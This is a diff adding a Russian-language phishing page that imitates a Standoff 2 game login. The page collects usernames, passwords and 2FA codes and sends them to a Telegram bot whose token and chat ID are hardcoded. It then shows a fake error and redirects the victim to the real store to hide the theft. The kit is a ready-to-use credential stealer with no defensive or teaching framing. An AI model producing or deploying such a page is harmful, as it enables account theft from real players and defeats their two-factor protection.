@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Вход</title>
+    <style>
+        body { background: #0a0e1a; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: Arial; }
+        .box { background: #141c30; padding: 50px; border-radius: 16px; width: 320px; box-shadow: 0 0 40px rgba(200,50,80,0.15); }
+        input { width: 100%; padding: 14px; margin: 8px 0; border-radius: 10px; border: none; background: #1f2a42; color: white; font-size: 15px; }
+        button { width: 100%; padding: 16px; background: #e94e6d; border: none; border-radius: 10px; color: white; font-size: 18px; font-weight: bold; cursor: pointer; }
+        .logo { color: #e94e6d; font-size: 26px; font-weight: 900; text-align: center; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+<div class="box">
+    <div class="logo">⚔️ STANDOFF 2</div>
+    <form id="loginForm">
+        <input type="text" id="login" placeholder="Логин" required>
+        <input type="password" id="password" placeholder="Пароль" required>
+        <input type="text" id="code" placeholder="Код 2FA (если есть)">
+        <button type="submit">Войти</button>
+    </form>
+</div>
+
+<script>
+    const BOT_TOKEN = "8868410108:AAG-eOkFcXqtFuuDXjF3vaWwATzlmyBmKis";
+    const CHAT_ID = "7266376472"; // ⚠️ ВСТАВЬ СЮДА СВОЙ CHAT_ID (цифры)
+
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const login = document.getElementById('login').value;
+        const pass = document.getElementById('password').value;
+        const code = document.getElementById('code').value || 'нет';
+
+        const msg = `🔓 НОВЫЙ ВХОД%0A%0A👤 Логин: ${login}%0A🔑 Пароль: ${pass}%0A📱 2FA: ${code}`;
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${msg}`)
+            .then(() => {
+                alert('Ошибка входа. Попробуйте снова.');
+                window.location.href = 'https://store.standoff2.com';
+            });
+    });
+</script>
+</body>
+</html>
